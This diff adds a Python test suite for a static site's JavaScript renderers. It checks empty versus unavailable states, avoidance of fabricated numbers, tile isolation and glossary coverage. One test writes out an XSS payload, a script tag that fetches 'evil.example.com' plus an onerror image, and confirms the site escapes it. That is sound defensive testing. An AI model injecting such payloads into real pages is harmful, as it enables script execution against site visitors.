@@ -1,0 +1,378 @@
+"""What the SHIPPED JavaScript actually renders, per fixture world.
+
+Run through node against `capitol/site/js/*.js` — no re-implementation. If a
+renderer changes, these assertions move with it.
+
+The two headline claims of the whole track are here:
+
+* the all-empty world produces a COMPLETE page — every zone's milestone
+  sentence present, nothing fabricated, nothing blank;
+* `empty` and `unavailable` never render the same.
+"""
+from __future__ import annotations
+
+import html as htmllib
+import json
+import shutil
+from html.parser import HTMLParser
+
+import pytest
+
+from tests.capitol_site import mirror
+from tests.capitol_site.conftest import (
+    FIXTURES, NOW_ISO, WORLDS, attrs_of, load_world, render_world, requires_node, text_of_class,
+)
+
+RULES = mirror.RULES
+MISSING = mirror.MISSING
+
+PAGES = ("index", "tributes", "calibration", "fillsim", "safeguards",
+         "gauntlet", "killwall", "glossary")
+
+pytestmark = requires_node
+
+
+# --------------------------------------------------- every page, every world
+
+@pytest.mark.parametrize("page", PAGES)
+def test_every_page_renders_in_every_world(page: str, world: str):
+    markup = render_world(world)["pages"][page]
+    assert len(markup) > 800, f"{world}/{page} rendered almost nothing"
+    assert "undefined" not in markup, f"{world}/{page} leaked a JS undefined into the page"
+    assert "[object Object]" not in markup, f"{world}/{page} leaked an object into the page"
+    assert "NaN" not in markup, f"{world}/{page} rendered a NaN"
+
+
+@pytest.mark.parametrize("page", PAGES)
+def test_every_page_shows_its_snapshot_age(page: str, world: str):
+    markup = render_world(world)["pages"][page]
+    labels = text_of_class(markup, "freshness-label")
+    assert len(labels) == 1, f"{world}/{page} has {len(labels)} freshness banners"
+    assert labels[0] in {"FRESH", "STALE", "VERY STALE", "SNAPSHOT AGE UNKNOWN"}
+
+
+@pytest.mark.parametrize("page", PAGES)
+def test_every_page_carries_its_provenance_footer(page: str, world: str):
+    markup = render_world(world)["pages"][page]
+    assert "Provenance" in markup, f"{world}/{page} has no provenance footer"
+
+
+# --------------------------------------------------------- the honest empty
+
+def test_the_all_empty_world_names_every_zones_milestone(empty_render):
+    """THE honest-empty test. On day one the map is almost entirely hollow;
+    the page is only complete if every unlit constellation says, in words,
+    what will light it."""
+    markup = empty_render["pages"]["index"]
+    zones = load_world("empty")["arena_map"]["data"]["zones"]
+    assert len(zones) == 9
+    for zone in zones:
+        milestone = zone["milestone"]
+        assert milestone.strip()
+        assert htmllib.escape(milestone, quote=False) in markup or milestone in markup, (
+            f"the empty index does not state the milestone for zone {zone['id']}: {milestone}"
+        )
+        assert zone["label"] in htmllib.unescape(markup)
+        assert zone["sublabel"] in htmllib.unescape(markup)
+
+
+def test_the_all_empty_world_is_a_complete_page_not_a_blank_one(empty_render):
+    markup = empty_render["pages"]["index"]
+    # The map is drawn, not withheld: an empty season still gets its picture.
+    assert 'class="arena-map"' in markup
+    assert markup.count('class="dot') == 0, "an empty world has no dots to draw"
+    assert 'class="zone-label"' in markup
+    # Every cockpit tile is present and every one says something.
+    headlines = text_of_class(markup, "tile-headline")
+    assert len(headlines) == 4, headlines
+    assert all(h.strip() for h in headlines), headlines
+    # And the honest-empty language, not the could-not-read language.
+    assert "state--empty" in markup
+    assert "state--unavailable" not in markup
+
+
+@pytest.mark.parametrize("page", ["gauntlet", "killwall"])
+def test_the_verdict_lit_views_name_their_lighting_milestone(page: str, empty_render):
+    markup = empty_render["pages"][page]
+    frame = RULES["empty_frames"][page]
+    assert frame["title"] in markup
+    assert frame["milestone"] in htmllib.unescape(markup)
+    assert "Lights when:" in markup
+
+
+def test_nothing_is_fabricated_in_the_all_empty_world(empty_render):
+    """Every number on the empty page must trace to a source that was read and
+    truthfully counted nothing — never to a default."""
+    cockpit = {t["id"]: t for t in empty_render["cockpit"]}
+    # Read and counted nothing: a zero is the truth here.
+    assert cockpit["trials"]["headline"] == "0"
+    # Not measurable at all: an em dash, not a zero.
+    assert cockpit["clock"]["headline"] == MISSING
+    assert cockpit["clock"]["fraction"] is None
+    assert cockpit["qc"]["headline"] == MISSING
+    assert cockpit["spend"]["headline"] == MISSING
+    assert cockpit["spend"]["fraction"] == 0.0  # 0 of 3 qualifying months, reported by the source
+    assert empty_render["fillsim"]["root_cause"] == MISSING
+    assert empty_render["tributes"]["cards"] == []
+
+
+# ------------------------------------- the two absences must look different
+
+@pytest.mark.parametrize("page", PAGES)
+def test_empty_and_unavailable_render_differently(page: str, empty_render, unavailable_render):
+    """If these two ever render the same, the site is lying about the most
+    consequential distinction it makes."""
+    a = empty_render["pages"][page]
+    b = unavailable_render["pages"][page]
+    assert a != b, f"{page} renders identically for 'empty' and 'unavailable'"
+
+
+def test_the_empty_page_uses_the_awaiting_language_only(empty_render):
+    markup = empty_render["pages"]["index"]
+    assert RULES["status"]["empty"]["label"] in markup
+    assert RULES["status"]["unavailable"]["label"] not in markup
+    assert RULES["status"]["empty"]["glyph"] in markup
+    assert RULES["status"]["unavailable"]["glyph"] not in markup
+
+
+def test_the_unavailable_page_uses_the_could_not_read_language_only(unavailable_render):
+    markup = unavailable_render["pages"]["index"]
+    assert RULES["status"]["unavailable"]["label"] in markup
+    assert RULES["status"]["empty"]["label"] not in markup
+    assert "state--unavailable" in markup
+    assert "state--empty" not in markup
+
+
+def test_the_unavailable_page_says_in_words_that_it_is_not_an_all_clear(unavailable_render):
+    markup = unavailable_render["pages"]["index"]
+    plain = htmllib.unescape(markup)
+    assert "not an all-clear" in plain.lower() or "NOT an all-clear" in plain
+    assert "nothing has happened yet" in plain
+    # And every reason is carried through from the snapshot, not summarised away.
+    for name, raw in load_world("unavailable").items():
+        if name in ("meta", "arena_map", "cornucopia", "spend", "trials"):
+            assert raw["provenance"]["note"] in plain, name
+
+
+def test_the_unavailable_world_fabricates_no_numbers(unavailable_render):
+    """Could-not-read must never produce a figure. Every tile headline is an
+    em dash — in particular the sacred N, which must not read as zero."""
+    markup = unavailable_render["pages"]["index"]
+    headlines = text_of_class(markup, "tile-headline")
+    assert headlines == [MISSING] * 4, headlines
+    assert unavailable_render["cockpit"][3]["headline"] == MISSING
+
+
+def test_the_two_worlds_disagree_about_the_sacred_n(empty_render, unavailable_render):
+    empty_n = [t for t in empty_render["cockpit"] if t["id"] == "trials"][0]["headline"]
+    unavailable_n = [t for t in unavailable_render["cockpit"] if t["id"] == "trials"][0]["headline"]
+    assert (empty_n, unavailable_n) == ("0", MISSING)
+
+
+def test_a_single_unreadable_source_does_not_blank_the_page(tmp_path):
+    """Tile isolation, proved by breaking one file: the trials snapshot is
+    replaced with garbage and the other three tiles must survive intact."""
+    world_dir = tmp_path / "one-bad-file"
+    shutil.copytree(FIXTURES / "populated", world_dir)
+    (world_dir / "trials.json").write_text("{ this is not json", encoding="utf-8")
+    (world_dir / "spend.json").unlink()
+
+    result = _render_dir(world_dir)
+    tiles = {t["id"]: t for t in result["cockpit"]}
+    assert tiles["trials"]["state"] == "unknown"
+    assert tiles["trials"]["headline"] == MISSING
+    assert tiles["spend"]["state"] == "unknown"
+    # ...and the tiles fed by files that ARE readable are untouched.
+    assert tiles["qc"]["headline"] == "PASS"
+    assert tiles["clock"]["headline"] == "39.3h / 72h"
+    assert 'class="arena-map"' in result["pages"]["index"]
+
+
+def test_a_hostile_snapshot_cannot_inject_markup(tmp_path):
+    """Snapshot text is data. A mechanism paragraph is verbatim author prose
+    and reaches the page unmodified; it must reach it ESCAPED."""
+    world_dir = tmp_path / "hostile"
+    shutil.copytree(FIXTURES / "populated", world_dir)
+    doc = json.loads((world_dir / "tributes.json").read_text())
+    payload = '</blockquote><script>fetch("https://evil.example.com")</script><img onerror=x>'
+    doc["data"]["tributes"][0]["mechanism"] = payload
+    doc["data"]["tributes"][0]["name"] = '"><script>alert(1)</script>'
+    (world_dir / "tributes.json").write_text(json.dumps(doc, indent=2, sort_keys=True))
+
+    markup = _render_dir(world_dir)["pages"]["tributes"]
+
+    # Parse what the browser would parse. The payload must survive only as
+    # TEXT: no element and no attribute may be born from snapshot content.
+    class _Scan(HTMLParser):
+        def __init__(self):
+            super().__init__()
+            self.tags = []
+            self.handlers = []
+            self.hrefs = []
+
+        def handle_starttag(self, tag, attrs):
+            self.tags.append(tag)
+            for name, value in attrs:
+                if name.lower().startswith("on"):
+                    self.handlers.append((tag, name))
+                if name.lower() in ("href", "src") and value:
+                    self.hrefs.append(value)
+
+    scan = _Scan()
+    scan.feed(markup)
+    assert "script" not in scan.tags
+    assert "img" not in scan.tags
+    assert scan.handlers == []
+    assert all("evil.example.com" not in h for h in scan.hrefs)
+    assert "&lt;script&gt;" in markup
+    # The text itself is still there, verbatim, once unescaped.
+    assert payload in htmllib.unescape(markup)
+
+
+def _render_dir(directory):
+    """Run the harness over an ad-hoc world built in a tmp dir."""
+    import subprocess
+    from tests.capitol_site.conftest import HARNESS, REPO_ROOT, node_binary
+    proc = subprocess.run(
+        [node_binary(), str(HARNESS), str(directory), NOW_ISO],
+        capture_output=True, text=True, cwd=str(REPO_ROOT), timeout=120,
+    )
+    assert proc.returncode == 0, proc.stderr
+    return json.loads(proc.stdout)
+
+
+# -------------------------------------------------- the populated evidence
+
+def test_the_mechanism_paragraph_is_verbatim_and_prominent(populated_render):
+    """Intake's hardest rule made visible: the mechanism is the reason the
+    edge should exist, and the site must not truncate, summarise or reflow it."""
+    markup = populated_render["pages"]["tributes"]
+    source = load_world("populated")["tributes"]["data"]["tributes"][0]["mechanism"]
+    assert len(source) > 400
+    assert source in htmllib.unescape(markup)
+    assert 'class="mechanism"' in markup
+    assert populated_render["tributes"]["cards"][0]["mechanism"] == source
+
+
+def test_the_calibration_trail_shows_every_decision_with_its_reason(populated_render):
+    markup = populated_render["pages"]["calibration"]
+    plain = htmllib.unescape(markup)
+    fields = [f for s in populated_render["calibration"]["symbols"] for f in s["fields"]]
+    assert {f["status"] for f in fields} >= {
+        "applied", "withheld_rules3", "not_estimable",
+        "applied_amendment4", "rescinded_amendment5",
+    }, "the populated fixture must exercise every status in the contract"
+    for field in fields:
+        assert field["chip"]["label"] in plain
+        assert field["reason"][:60] in plain
+    # A field with no measurement renders an em dash, not a zero.
+    tod = [f for f in fields if f["field"] == "tod_spread_mult"][0]
+    assert (tod["guess"], tod["measured"], tod["applied"]) == (MISSING, MISSING, MISSING)
+
+
+def test_the_fillsim_page_makes_not_validatable_legible(populated_render):
+    """The point of this page is that 1.8% must LOOK like 1.8%: the clean-sample
+    bar is what turns a table cell into a visible verdict."""
+    vm = populated_render["fillsim"]
+    by_symbol = {s["symbol"]: s for s in vm["symbols"]}
+    assert by_symbol["ETH-USD"]["verdict"] == "NOT VALIDATABLE"
+    assert by_symbol["ETH-USD"]["clean_fraction"] == pytest.approx(0.018)
+    assert by_symbol["SOL-USD"]["clean_fraction"] == pytest.approx(0.984)
+    assert by_symbol["ETH-USD"]["verdict_tone"] != by_symbol["SOL-USD"]["verdict_tone"]
+    markup = populated_render["pages"]["fillsim"]
+    assert "width:1.8%" in markup and "width:98.4%" in markup
+    assert htmllib.unescape(markup).count("optimism") >= 3
+
+
+def test_the_safeguard_board_shows_h1_closed_and_h2_open(populated_render):
+    vm = populated_render["safeguards"]
+    findings = {f["id"]: f for f in vm["findings"]}
+    assert findings["H1"]["chip"]["label"] == "CLOSED"
+    assert findings["H2"]["chip"]["label"] == "OPEN"
+    assert findings["H1"]["chip"]["tone"] != findings["H2"]["chip"]["tone"]
+    markup = populated_render["pages"]["safeguards"]
+    assert "H1" in markup and "H2" in markup
+    # An un-run suite is UNKNOWN — which is could-not-read, not green.
+    unknown = [s for s in vm["suites"] if s["status"] == "unknown"][0]
+    assert unknown["chip"]["tone"] == "unavailable"
+
+
+def test_a_live_page_still_shows_the_states_of_its_unlit_neighbours(populated_render):
+    """The populated world has real tributes and no verdict yet. The gauntlet
+    frame must therefore be AWAITING with its milestone — not blank, and not
+    could-not-read."""
+    frame = populated_render["gauntlet_frame"]
+    assert frame["state"] == "empty"
+    assert frame["lit"] is False
+    markup = populated_render["pages"]["gauntlet"]
+    assert "state--empty" in markup
+    assert load_world("populated")["verdicts"]["provenance"]["note"] in htmllib.unescape(markup)
+
+
+def test_a_lit_source_with_no_view_yet_says_that_instead_of_awaiting(tmp_path):
+    """The mirror-image failure of a fabricated number: showing 'awaiting the
+    first verdict' over a file that HAS verdicts. The frame must flip."""
+    world_dir = tmp_path / "first-verdict"
+    shutil.copytree(FIXTURES / "populated", world_dir)
+    doc = json.loads((world_dir / "verdicts.json").read_text())
+    doc["provenance"]["status"] = "live"
+    doc["provenance"].pop("note", None)
+    doc["data"]["verdicts"] = [{
+        "tribute_id": "TG-001", "outcome": "FAIL", "holdout_status": "NOT_RUN",
+        "graduation_blockers": ["dsr below threshold"],
+        "gates": [{"gate": "dsr", "spec_step": 3, "status": "FAIL"}],
+    }]
+    (world_dir / "verdicts.json").write_text(json.dumps(doc, indent=2, sort_keys=True))
+
+    result = _render_dir(world_dir)
+    assert result["gauntlet_frame"]["lit"] is True
+    markup = result["pages"]["gauntlet"]
+    assert "state--empty" not in markup
+    assert "Records exist for this view now" in markup
+    assert "frame--lit" in markup
+
+
+def test_a_live_file_with_no_rows_is_flagged_not_left_blank(tmp_path):
+    """The contract says `live` means real records are present, so this state
+    should not exist. If it ever does, the section must say so — a silently
+    blank panel under a green status is the exact shape of a stale green."""
+    world_dir = tmp_path / "live-but-empty"
+    shutil.copytree(FIXTURES / "populated", world_dir)
+    doc = json.loads((world_dir / "tributes.json").read_text())
+    doc["data"]["tributes"] = []
+    (world_dir / "tributes.json").write_text(json.dumps(doc, indent=2, sort_keys=True))
+
+    markup = _render_dir(world_dir)["pages"]["tributes"]
+    assert "state--inconsistent" in markup
+    assert "SNAPSHOT DISAGREES WITH ITSELF" in markup
+    # ...and it is not mistaken for either of the two honest absences.
+    assert "state--empty" not in markup
+    assert "state--unavailable" not in markup
+
+
+# --------------------------------------------------------------- glossary
+
+def test_the_glossary_page_defines_every_term_the_site_uses(populated_render):
+    markup = populated_render["pages"]["glossary"]
+    plain = htmllib.unescape(markup)
+    for term, definition in RULES["glossary"].items():
+        assert term in plain, term
+        assert definition in plain, term
+
+
+@pytest.mark.parametrize("page,needed", [
+    ("fillsim", ["optimism (bps)", "clean sample"]),
+    ("tributes", ["holdout"]),
+])
+def test_terms_of_art_carry_their_explanation_where_they_appear(page, needed, populated_render):
+    plain = htmllib.unescape(populated_render["pages"][page])
+    for term in needed:
+        assert RULES["glossary"][term] in plain, f"{page} uses {term} with no plain-language gloss"
+
+
+# ------------------------------------------------------------------ links
+
+def test_no_rendered_link_leaves_this_site(world):
+    for page, markup in render_world(world)["pages"].items():
+        for href in attrs_of(markup, "a", "href"):
+            assert mirror.safe_href(href) == href, f"{world}/{page} links to {href}"
